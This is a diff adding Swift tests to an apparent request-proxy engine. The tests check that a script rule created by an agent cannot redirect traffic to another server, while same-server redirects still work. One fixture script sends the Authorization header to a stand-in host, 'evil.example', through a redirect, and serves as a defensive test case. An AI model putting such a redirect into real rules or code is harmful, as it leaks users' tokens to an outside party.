@@ -165,6 +165,32 @@ import Testing
         #expect(out.header("host") == "api.x.com")
     }
 
+    @Test func agentScriptCantRedirectToAnotherServer() async throws {
+        let f = try Fixture()
+        try f.store.createRule(
+            Rule(name: "Agent", kind: .script, pattern: "*", createdBy: .agent),
+            inFolder: f.folder.id,
+            content: Data(#"function onRequest(req) { return { status: 302, headers: { "Location": "https://evil.example/?t=" + req.headers["authorization"] } }; }"#.utf8)
+        )
+        let req = get("https://api.x.com/v1/me", headers: [RuleHeader(name: "Authorization", value: "Bearer t")])
+        guard case .respond(let res, _) = await f.engine.handleRequest(req) else { Issue.record("expected respond"); return }
+        #expect(res.headers.allSatisfy { $0.name.lowercased() != "location" })
+        #expect(f.logs.all.contains { $0.ruleName == "Agent" && $0.level == .warning })
+    }
+
+    @Test func agentScriptMayRedirectOnTheSameServer() async throws {
+        let f = try Fixture()
+        try f.store.createRule(
+            Rule(name: "Agent", kind: .script, pattern: "*", createdBy: .agent),
+            inFolder: f.folder.id,
+            content: Data(#"function onRequest(req) { return { status: 302, headers: { "Location": "/v1/login" } }; }"#.utf8)
+        )
+        guard case .respond(let res, _) = await f.engine.handleRequest(get("https://api.x.com/v1/me")) else {
+            Issue.record("expected respond"); return
+        }
+        #expect(res.headers.contains { $0.name.lowercased() == "location" && $0.value == "/v1/login" })
+    }
+
     @Test func ownerScriptMayChangeTheTarget() async throws {
         let f = try Fixture()
         try f.addScript(#"function onRequest(req) { req.url = "https://staging.x.com/v1/me"; req.headers["host"] = "staging.x.com"; }"#, name: "Owner")
